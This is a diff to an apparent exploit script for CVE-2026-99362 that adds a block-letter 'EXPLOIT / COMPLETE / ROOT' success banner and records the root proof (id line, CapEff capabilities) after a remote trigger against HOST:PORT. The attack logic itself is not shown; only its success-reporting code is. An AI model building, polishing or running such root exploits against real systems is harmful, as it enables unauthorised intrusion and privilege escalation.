@@ -285,6 +285,57 @@ def _proof_any():
     return txt if txt else _proof_remote()
 
 
+# 5-row block font, only the glyphs the success banner needs.
+_FONT = {
+    "E": ("####", "#...", "###.", "#...", "####"),
+    "X": ("#..#", "#..#", ".##.", "#..#", "#..#"),
+    "P": ("###.", "#..#", "###.", "#...", "#..."),
+    "L": ("#...", "#...", "#...", "#...", "####"),
+    "O": (".##.", "#..#", "#..#", "#..#", ".##."),
+    "I": ("###", ".#.", ".#.", ".#.", "###"),
+    "T": ("###", ".#.", ".#.", ".#.", ".#."),
+    "C": (".###", "#...", "#...", "#...", ".###"),
+    "M": ("#...#", "##.##", "#.#.#", "#...#", "#...#"),
+    "R": ("###.", "#..#", "###.", "#.#.", "#..#"),
+}
+
+
+def _art(text):
+    rows = [""] * 5
+    for ch in text:
+        g = _FONT.get(ch)
+        if g is None:
+            rows = [r + "  " for r in rows]
+            continue
+        for i in range(5):
+            rows[i] += g[i].replace("#", "\u2588").replace(".", " ") + "  "
+    return [r.rstrip() for r in rows]
+
+
+def _banner(proof):
+    """One unmistakable success block: EXPLOIT / COMPLETE / ROOT + id."""
+    first = proof.splitlines()[0] if proof else ""
+    cap = next((ln.strip() for ln in proof.splitlines()
+                if ln.startswith("CapEff")), "")
+    color = sys.stdout.isatty() or os.environ.get("TF_COLOR", "0") in (
+        "1", "yes", "true")
+    g = "\033[1;32m" if color else ""
+    y = "\033[1;93m" if color else ""
+    z = "\033[0m" if color else ""
+    print()
+    print(g + "\n".join(_art("EXPLOIT")) + z)
+    print()
+    print(g + "\n".join(_art("COMPLETE")) + z)
+    print()
+    print(y + "\n".join(_art("ROOT")) + z)
+    print()
+    print(y + "  " + first + z)
+    if cap:
+        print(y + "  " + cap + z)
+    print(g + "  CVE-2026-99362 -- root on %s:%s" % (HOST, PORT) + z)
+    print()
+
+
 # --------------------------------------------------------------- instrument
 class KC:
     """Verification only: never feeds a decision."""
@@ -2452,12 +2503,11 @@ def run_endgame(ch, args):
     [s.close() for s in NM]
     GX.close()
     if proof:
-        first = proof.splitlines()[0] if proof else ""
-        log("")
-        log("=" * 62)
-        log("  ROOT  id: %s" % first)
-        log("  proof read via %s" % proof_src)
-        log("=" * 62)
+        _banner(proof)
+        rec("root", id=proof.splitlines()[0], proof_src=proof_src,
+            caps=next((ln.strip() for ln in proof.splitlines()
+                       if ln.startswith("CapEff")), ""))
+        log("full proof (read via %s):" % proof_src)
         log(proof)
     else:
         log("[!] trigger sent, no proof appeared (local or NFS read)")
